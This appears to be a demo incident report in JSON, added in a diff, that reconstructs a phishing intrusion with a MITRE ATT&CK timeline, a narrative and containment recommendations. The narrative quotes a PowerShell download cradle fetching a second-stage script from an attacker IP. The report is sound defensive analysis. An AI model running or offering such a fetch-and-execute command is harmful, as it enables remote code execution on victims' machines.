@@ -1,0 +1,58 @@
+{
+  "incident_id": "INC-DEMO002",
+  "generated_at": "2025-04-22T13:22:00Z",
+  "executive_summary": "On 22 April 2025, between 13:04 and 13:16 UTC, an attacker successfully compromised workstation WS-117 by delivering a spearphishing email with a macro-enabled Word document (Q2-Budget-Review.docm) to the user john.smith@acme.local. Upon opening the document, embedded macros executed a PowerShell stager that downloaded a second-stage payload from the attacker-controlled IP 185.243.96.12.\n\nThe attacker immediately established persistence via a scheduled task disguised as 'WindowsUpdate', then enumerated the corporate Finance file share on SRV-FILES-01. The incident culminated in the exfiltration of approximately 127 MB of data over HTTPS to a typosquatted domain (sharepoint-acme-files.onedrive-storage.net) designed to evade proxy inspection by mimicking Microsoft's OneDrive service.\n\nThe full attack chain from phish delivery to exfiltration completed in under 12 minutes, indicating a practiced, well-prepared adversary. The use of a cloud storage lookalike domain for exfiltration suggests deliberate defence evasion tradecraft. Immediate containment and forensic investigation of WS-117 are required.",
+  "mitre_timeline": [
+    {
+      "timestamp": "2025-04-22T13:04:17Z",
+      "description": "Macro-enabled Word document Q2-Budget-Review.docm opened from spearphishing domain",
+      "tactic": "initial-access",
+      "technique_id": "T1566.001",
+      "technique_name": "Spearphishing Attachment",
+      "confidence": 0.93
+    },
+    {
+      "timestamp": "2025-04-22T13:06:02Z",
+      "description": "WINWORD.EXE macro spawned PowerShell stager — IEX download cradle from 185.243.96.12",
+      "tactic": "execution",
+      "technique_id": "T1204.002",
+      "technique_name": "Malicious File",
+      "confidence": 0.96
+    },
+    {
+      "timestamp": "2025-04-22T13:07:45Z",
+      "description": "Scheduled task 'WindowsUpdate' created at ONLOGON running C:\\Users\\Public\\updater.exe for persistence",
+      "tactic": "persistence",
+      "technique_id": "T1053.005",
+      "technique_name": "Scheduled Task/Job",
+      "confidence": 0.88
+    },
+    {
+      "timestamp": "2025-04-22T13:11:30Z",
+      "description": "Finance share on SRV-FILES-01 accessed by john.smith — pre-exfiltration file enumeration",
+      "tactic": "discovery",
+      "technique_id": "T1083",
+      "technique_name": "File and Directory Discovery",
+      "confidence": 0.79
+    },
+    {
+      "timestamp": "2025-04-22T13:16:08Z",
+      "description": "127 MB HTTPS exfiltration to typosquatted OneDrive domain sharepoint-acme-files.onedrive-storage.net",
+      "tactic": "exfiltration",
+      "technique_id": "T1567.002",
+      "technique_name": "Exfiltration to Cloud Storage",
+      "confidence": 0.82
+    }
+  ],
+  "storyline": "## Attack Reconstruction\n\n**13:04 UTC — Initial Access (phish-001)**\nDefender for Endpoint raised alert da-5501 when `john.smith@acme.local` opened `Q2-Budget-Review.docm` delivered from the domain `spearphish-eu.com`. The document is a macro-enabled Office file (.docm), and the source domain is hosted on a bulletproof-hosting AS not associated with any legitimate business partner. The subject line and filename suggest targeted, finance-themed social engineering. Confidence: 93%.\n\n**13:06 UTC — Execution (phish-002)**\nTwo minutes after opening the document, `WINWORD.EXE` spawned `cmd.exe`, which in turn launched `powershell.exe` with a hidden window and an IEX download cradle: `(New-Object Net.WebClient).DownloadString('http://185.243.96.12/stage2.ps1')`. This is a classic macro-triggered PowerShell stager (T1204.002) retrieving a second-stage payload from an attacker-controlled server. The hidden window flag and lack of a console indicate deliberate evasion of user-visible indicators. Confidence: 96%.\n\n**13:07 UTC — Persistence (phish-003)**\nWithin 103 seconds of execution, a scheduled task named `WindowsUpdate` was created (Windows Security event 4698) to run `C:\\Users\\Public\\updater.exe` at every logon. The task name is chosen to blend with legitimate Windows maintenance tasks. The `Public` directory is world-writable and commonly abused as a staging area for persistence payloads. Confidence: 88%.\n\n**13:11 UTC — Discovery (phish-004)**\nFour minutes later, Windows Security event 5145 recorded access to the Finance share (`\\\\SRV-FILES-01\\Finance`) from WS-117 using `john.smith`'s credentials. The wildcard access pattern across the share is consistent with automated file enumeration prior to staging data for exfiltration. Confidence: 79%.\n\n**13:16 UTC — Exfiltration (phish-005)**\nThe attacker exfiltrated **127 MB** of data over HTTPS to `91.195.240.117`, which resolves to `sharepoint-acme-files.onedrive-storage.net` — a domain typosquatting Microsoft's legitimate OneDrive service to evade content-inspection proxies. The transfer lasted 312 seconds, consistent with bulk document upload. The gap between Finance share access and exfiltration (4 min 38 s) suggests automated staging and compression before transmission. Confidence: 82%.\n\n**Low-confidence gap:** No process telemetry was captured on WS-117 between the share access and the outbound upload. It is possible that file staging, compression, or encryption occurred during this window. Analysts should acquire a forensic image of WS-117 and inspect temp directories for archive tools and staged files.",
+  "recommendations": [
+    "Block outbound traffic to 91.195.240.117 and the domain sharepoint-acme-files.onedrive-storage.net at the perimeter firewall immediately.",
+    "Block the C2 IP 185.243.96.12 at the perimeter firewall and review proxy/DNS logs for any other internal hosts that contacted this IP.",
+    "Isolate WS-117 from the network and acquire a forensic image before any remediation to preserve evidence of the staged payload and macro artefacts.",
+    "Disable and delete the 'WindowsUpdate' scheduled task on WS-117; hash and submit updater.exe to sandbox analysis before deletion.",
+    "Reset credentials for john.smith@acme.local and revoke all active Entra ID sessions and tokens to prevent token-reuse attacks.",
+    "Audit the Finance share on SRV-FILES-01 to determine which files were accessed; notify the Data Protection Officer if financial or customer PII data may have been exfiltrated.",
+    "Deploy email gateway rules to quarantine .docm and other macro-enabled file types sent from external senders; enable Protected View enforcement in Office group policies.",
+    "Review DNS allow-list and proxy policy — block *.onedrive-storage.net as this TLD pattern is not a legitimate Microsoft domain."
+  ]
+}
